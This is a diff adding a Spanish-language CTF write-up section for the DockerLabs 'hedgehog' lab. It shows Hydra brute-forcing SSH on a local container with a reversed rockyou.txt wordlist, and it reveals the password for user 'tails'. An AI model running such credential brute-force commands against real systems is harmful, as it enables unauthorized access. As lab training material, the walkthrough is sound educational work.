@@ -147,3 +147,60 @@ Permission denied, please try again.
 | **Estado del servicio** | Autenticación por contraseña habilitada (`Permission denied`) |
 
 > **Conclusión:** El servicio SSH solicita contraseña para el usuario `tails` sin rechazar la conexión, lo que confirma un vector viable para ejecutar un ataque de fuerza bruta automatizado con diccionario.
+
+## 🔑 3. Explotación (Acceso Inicial)
+
+### 3.1 Ataque de fuerza bruta inicial con Hydra
+
+En primera instancia, se ejecutó `hydra` contra el servicio SSH utilizando el diccionario `rockyou.txt` en su orden estándar para el usuario `tails`. Sin embargo, la velocidad de procesamiento (~200 intentos/minuto) proyectaba un tiempo excesivo de ejecución (más de 1,000 horas), por lo que se interrumpió el proceso:
+
+```bash
+┌──(kali㉿kali)-[~/Documentos/DOCKER-LABS/hedgehog]
+└─$ hydra -l tails -P /usr/share/wordlists/rockyou.txt ssh://172.17.0.2
+Hydra v9.7 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra ([https://github.com/vanhauser-thc/thc-hydra](https://github.com/vanhauser-thc/thc-hydra)) starting at 2026-12-13 12:53:17
+[WARNING] Many SSH configurations limit the number of parallel tasks, it is recommended to reduce the tasks: use -t 4
+[WARNING] Restorefile (you have 10 seconds to abort... (use option -I to skip waiting)) from a previous session found, to prevent overwriting, ./hydra.restore
+[DATA] max 16 tasks per 1 server, overall 16 tasks, 14344399 login tries (l:1/p:14344399), ~896525 tries per task
+[DATA] attacking ssh://172.17.0.2:22/
+[STATUS] 241.00 tries/min, 241 tries in 00:01h, 14344159 to do in 991:60h, 15 active
+[STATUS] 226.67 tries/min, 680 tries in 00:03h, 14343723 to do in 1054:42h, 12 active
+[STATUS] 202.00 tries/min, 1414 tries in 00:07h, 14342989 to do in 1183:25h, 12 active
+^CThe session file ./hydra.restore was written. Type "hydra -R" to resume session.
+```
+
+---
+
+### 3.2 Optimización del diccionario y obtención de credenciales
+
+Para reducir el tiempo de búsqueda, se invirtió el orden de `rockyou.txt` con `tac` y se limpiaron los espacios en blanco iniciales mediante `sed`, guardando el resultado en `rockyou_invertido.txt`. Posteriormente, se relanzó el ataque con `hydra`, logrando encontrar la contraseña válida en apenas **32 segundos**:
+
+```bash
+┌──(kali㉿kali)-[~/Documentos/DOCKER-LABS/hedgehog]
+└─$ tac /usr/share/wordlists/rockyou.txt | sed 's/^[[:space:]]*//' > rockyou_invertido.txt
+
+┌──(kali㉿kali)-[~/Documentos/DOCKER-LABS/hedgehog]
+└─$ hydra -l tails -P rockyou_invertido.txt ssh://172.17.0.2 
+Hydra v9.7 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra ([https://github.com/vanhauser-thc/thc-hydra](https://github.com/vanhauser-thc/thc-hydra)) starting at 2026-12-13 13:15:30
+[WARNING] Many SSH configurations limit the number of parallel tasks, it is recommended to reduce the tasks: use -t 4
+[WARNING] Restorefile (you have 10 seconds to abort... (use option -I to skip waiting)) from a previous session found, to prevent overwriting, ./hydra.restore
+[DATA] max 16 tasks per 1 server, overall 16 tasks, 14344389 login tries (l:1/p:14344389), ~896525 tries per task
+[DATA] attacking ssh://172.17.0.2:22/
+[22][ssh] host: 172.17.0.2   login: tails   password: 3117548331
+1 of 1 target successfully completed, 1 valid password found
+[WARNING] Writing restore file because 1 final worker threads did not complete until end.
+[ERROR] 1 target did not resolve or could not be connected
+[ERROR] 0 target did not complete
+Hydra ([https://github.com/vanhauser-thc/thc-hydra](https://github.com/vanhauser-thc/thc-hydra)) finished at 2026-12-13 13:16:02
+```
+
+#### Credenciales obtenidas
+
+| Servicio | Puerto | Usuario | Contraseña |
+| :--- | :---: | :---: | :---: |
+| **SSH** | `22/tcp` | `tails` | `3117548331` |
+
+> **Nota:** Si ya incluiste la explicación detallada de `tac` y `sed` en el punto **2.4**, puedes mantenerla allí y dejar esta sección enfocada directamente en la ejecución del ataque y la obtención de la contraseña.
